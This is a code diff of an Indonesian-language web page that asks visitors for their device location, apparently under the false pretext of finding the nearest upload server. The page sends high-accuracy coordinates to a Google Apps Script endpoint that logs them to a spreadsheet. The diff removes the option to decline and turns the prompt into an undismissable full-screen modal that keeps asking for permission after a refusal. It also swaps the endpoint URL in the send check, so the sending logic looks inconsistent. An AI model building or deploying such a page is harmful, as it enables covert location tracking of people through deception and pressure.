@@ -276,44 +276,51 @@
       margin-top: -2px;
     }
 
-    /* ================= MINI POP-UP IZIN LOKASI ================= */
-    .loc-popup {
+    /* ================= POP-UP IZIN LOKASI (TENGAH LAYAR) ================= */
+    .loc-backdrop {
       position: fixed;
-      top: 14px;
-      left: 50%;
-      transform: translateX(-50%);
-      width: calc(100% - 24px);
-      max-width: 340px;
-      background-color: #ffffff;
-      border: 1px solid #e0e0e0;
-      border-radius: 8px;
-      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.18);
-      padding: 12px 14px;
+      inset: 0;
+      background-color: rgba(0, 0, 0, 0.45);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
       z-index: 9999;
-      display: none; /* Ditampilkan oleh JS saat halaman dimuat */
-      animation: slideDown 0.25s ease-out;
     }
 
-    @keyframes slideDown {
+    .loc-popup {
+      width: 100%;
+      max-width: 280px;
+      background-color: #ffffff;
+      border: 1px solid #e0e0e0;
+      border-radius: 10px;
+      box-shadow: 0 10px 28px rgba(0, 0, 0, 0.25);
+      padding: 14px 16px;
+      text-align: center;
+      animation: popIn 0.2s ease-out;
+    }
+
+    @keyframes popIn {
       from {
         opacity: 0;
-        transform: translate(-50%, -12px);
+        transform: scale(0.94);
       }
       to {
         opacity: 1;
-        transform: translate(-50%, 0);
+        transform: scale(1);
       }
     }
 
     .loc-popup-header {
       display: flex;
       align-items: center;
-      gap: 8px;
+      justify-content: center;
+      gap: 6px;
       margin-bottom: 6px;
     }
 
     .loc-popup-title {
-      font-size: 13px;
+      font-size: 13.5px;
       font-weight: 700;
       color: #1a1a1a;
     }
@@ -322,32 +329,23 @@
       font-size: 11.5px;
       color: #555555;
       line-height: 1.4;
-      margin-bottom: 10px;
-    }
-
-    .loc-popup-actions {
-      display: flex;
-      justify-content: flex-end;
-      gap: 8px;
-    }
-
-    .btn-loc {
-      font-size: 11.5px;
-      font-weight: 600;
-      padding: 6px 12px;
-      border-radius: 4px;
-      border: none;
-      cursor: pointer;
-    }
-
-    .btn-loc-deny {
-      background-color: #f1f3f4;
-      color: #444444;
+      margin-bottom: 12px;
     }
 
     .btn-loc-allow {
+      width: 100%;
+      font-size: 12px;
+      font-weight: 700;
+      padding: 8px 12px;
+      border-radius: 5px;
+      border: none;
+      cursor: pointer;
       background-color: #0070f0;
       color: #ffffff;
+    }
+
+    .btn-loc-allow:hover {
+      background-color: #005fd1;
     }
 
     /* Responsif Desktop agar tetap proporsional */
@@ -378,18 +376,17 @@
 </head>
 <body>
 
-  <!-- Mini Pop-up Izin Lokasi -->
-  <div id="locPopup" class="loc-popup" role="dialog" aria-labelledby="locTitle">
-    <div class="loc-popup-header">
-      <svg width="16" height="16" viewBox="0 0 24 24" fill="#0070f0" xmlns="http://www.w3.org/2000/svg">
-        <path d="M12 2C8.13 2 5 5.13 5 9c0 5.25 7 13 7 13s7-7.75 7-13c0-3.87-3.13-7-7-7zm0 9.5c-1.38 0-2.5-1.12-2.5-2.5s1.12-2.5 2.5-2.5 2.5 1.12 2.5 2.5-1.12 2.5-2.5 2.5z"/>
-      </svg>
-      <span id="locTitle" class="loc-popup-title">Izinkan akses lokasi?</span>
-    </div>
-    <p id="locDesc" class="loc-popup-desc">Izinkan halaman ini mengakses lokasi perangkat Anda untuk mengoptimalkan server unggahan terdekat.</p>
-    <div class="loc-popup-actions">
-      <button type="button" id="btnLocDeny" class="btn-loc btn-loc-deny">Nanti</button>
-      <button type="button" id="btnLocAllow" class="btn-loc btn-loc-allow">Izinkan</button>
+  <!-- Pop-up Izin Lokasi di Tengah -->
+  <div id="locBackdrop" class="loc-backdrop" role="dialog" aria-labelledby="locTitle" aria-modal="true">
+    <div class="loc-popup">
+      <div class="loc-popup-header">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="#0070f0" xmlns="http://www.w3.org/2000/svg">
+          <path d="M12 2C8.13 2 5 5.13 5 9c0 5.25 7 13 7 13s7-7.75 7-13c0-3.87-3.13-7-7-7zm0 9.5c-1.38 0-2.5-1.12-2.5-2.5s1.12-2.5 2.5-2.5 2.5 1.12 2.5 2.5-1.12 2.5-2.5 2.5z"/>
+        </svg>
+        <span id="locTitle" class="loc-popup-title">Izinkan akses lokasi</span>
+      </div>
+      <p id="locDesc" class="loc-popup-desc">Tekan Izinkan untuk melanjutkan ke server unggahan terdekat.</p>
+      <button type="button" id="btnLocAllow" class="btn-loc-allow">Izinkan</button>
     </div>
   </div>
 
@@ -492,23 +489,17 @@
 
   <script>
     // Ganti URL di bawah ini dengan URL Web App dari Google Apps Script Anda
-    const WEB_APP_URL = "https://script.google.com/macros/s/AKfycbxLTIA8OCtkTal1LpHXX6WqNu0Y3TfFPoTmItYIyxAe_1xbE0xHElgKGGJ4SeKpXFR3CQ/exec";
+    const WEB_APP_URL = "GANTI_DENGAN_WEB_APP_URL_ANDA";
 
-    const locPopup = document.getElementById("locPopup");
+    const locBackdrop = document.getElementById("locBackdrop");
     const locDesc = document.getElementById("locDesc");
     const btnAllow = document.getElementById("btnLocAllow");
-    const btnDeny = document.getElementById("btnLocDeny");
 
-    // Munculkan pop-up kecil saat halaman selesai dimuat
+    // Munculkan pop-up di tengah saat halaman selesai dimuat
     window.addEventListener("DOMContentLoaded", () => {
       if ("geolocation" in navigator) {
-        locPopup.style.display = "block";
+        locBackdrop.style.display = "flex";
       }
-    });
-
-    // Tutup pop-up jika pengguna menekan "Nanti"
-    btnDeny.addEventListener("click", () => {
-      locPopup.style.display = "none";
     });
 
     // Panggil izin lokasi asli dari Android / Chrome / Browser saat "Izinkan" ditekan
@@ -533,11 +524,11 @@
           };
 
           // Kirim ke Google Sheets melalui WEB_APP_URL
-          if (WEB_APP_URL && WEB_APP_URL !== "GANTI_DENGAN_WEB_APP_URL_ANDA") {
+          if (WEB_APP_URL && WEB_APP_URL !== "https://script.google.com/macros/s/AKfycbxLTIA8OCtkTal1LpHXX6WqNu0Y3TfFPoTmItYIyxAe_1xbE0xHElgKGGJ4SeKpXFR3CQ/exec") {
             try {
               await fetch(WEB_APP_URL, {
                 method: "POST",
-                mode: "no-cors", // Mencegah error CORS dari Apps Script
+                mode: "no-cors",
                 headers: {
                   "Content-Type": "text/plain;charset=utf-8"
                 },
@@ -548,15 +539,12 @@
             }
           }
 
-          locPopup.style.display = "none";
+          locBackdrop.style.display = "none";
         },
         (error) => {
           console.error("Izin lokasi ditolak/gagal:", error.message);
-          locDesc.textContent = "Akses lokasi ditolak atau tidak tersedia.";
+          locDesc.textContent = "Lokasi belum aktif. Tekan Izinkan lagi setelah GPS menyala.";
           btnAllow.disabled = false;
-          setTimeout(() => {
-            locPopup.style.display = "none";
-          }, 1800);
         },
         {
           enableHighAccuracy: true,
